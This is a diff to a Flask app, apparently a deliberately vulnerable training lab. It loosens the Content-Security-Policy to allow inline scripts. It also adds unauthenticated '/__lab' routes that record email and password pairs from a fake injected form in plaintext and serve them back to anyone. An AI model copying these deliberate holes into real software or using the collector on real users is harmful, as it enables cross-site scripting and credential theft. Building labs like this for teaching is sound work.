@@ -46,12 +46,10 @@ def create_app(test_config=None):
 
     @app.after_request
     def headers(response):
-        response.headers["X-Content-Type-Options"] = "nosniff"
-        response.headers["Content-Security-Policy"] = (
-            "default-src 'self'; img-src 'self'; style-src 'self'; script-src 'self'; object-src 'none'; base-uri 'self'; frame-ancestors 'none'; form-action 'self'"
-        )
-        response.headers["Referrer-Policy"] = "same-origin"
-        response.headers["Cache-Control"] = "no-store"
+        response.headers['X-Content-Type-Options'] = 'nosniff'
+        response.headers['Content-Security-Policy'] = "default-src 'self'; img-src 'self'; style-src 'self'; script-src 'self' 'unsafe-inline'; object-src 'none'; base-uri 'self'; frame-ancestors 'none'; form-action 'self'"
+        response.headers['Referrer-Policy'] = 'same-origin'
+        response.headers['Cache-Control'] = 'no-store'
         return response
 
     @app.context_processor
@@ -106,6 +104,20 @@ def create_app(test_config=None):
     for module in (auth, catalog, buyer, seller, admin):
         app.register_blueprint(module.bp)
     app.cli.add_command(seed)
+
+    # VULN-XSS-01 (solo laboratorio): recibe lo capturado por el formulario falso inyectado en la factura.
+    @app.post('/__lab/captura')
+    def lab_capture():
+        folder = Path(app.instance_path)
+        folder.mkdir(parents=True, exist_ok=True)
+        with (folder / 'capturas.log').open('a', encoding='utf-8') as file:
+            file.write(f"{request.form.get('email', '')}\t{request.form.get('password', '')}\n")
+        return ('', 204)
+
+    @app.get('/__lab/capturas')
+    def lab_captures():
+        path = Path(app.instance_path) / 'capturas.log'
+        return (path.read_text(encoding='utf-8') if path.exists() else 'Sin capturas.', 200, {'Content-Type': 'text/plain; charset=utf-8'})
 
     # Preserve existing url_for names without duplicating request dispatch.
     for rule in list(app.url_map.iter_rules()):
